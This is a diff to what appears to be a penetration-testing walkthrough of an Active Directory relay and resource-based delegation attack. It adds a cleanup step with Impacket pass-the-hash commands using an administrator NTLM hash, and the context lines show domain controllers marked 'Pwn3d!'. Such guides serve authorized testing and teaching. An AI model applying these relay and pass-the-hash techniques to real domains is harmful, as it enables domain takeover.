@@ -267,6 +267,15 @@ SMB         10.10.20.52     445    DC02             [+] offsec.nl\administrator:
 SMB         10.10.20.53     445    DC03             [+] offsec.nl\administrator:97f2592347d8fbe42be381726ff9ea83 (Pwn3d!)
 ```
 
+### Step 9 - Clean up
+
+`ntlmrelayx.py` added a computer account and gave it delegation rights on the relayed account, in this example `DC02$`. Remove both with Impacket when you are done.
+
+```plain
+rbcd.py -delegate-from 'JDIWKAKA$' -delegate-to 'DC02$' -action remove -dc-ip 10.10.20.53 -hashes :97f2592347d8fbe42be381726ff9ea83 offsec.nl/administrator
+addcomputer.py -computer-name 'JDIWKAKA$' -delete -dc-ip 10.10.20.53 -hashes :97f2592347d8fbe42be381726ff9ea83 offsec.nl/administrator
+```
+
 ## URL list
 
 - [Github.com - printerbug.py](https://github.com/dirkjanm/krbrelayx/blob/master/printerbug.py)
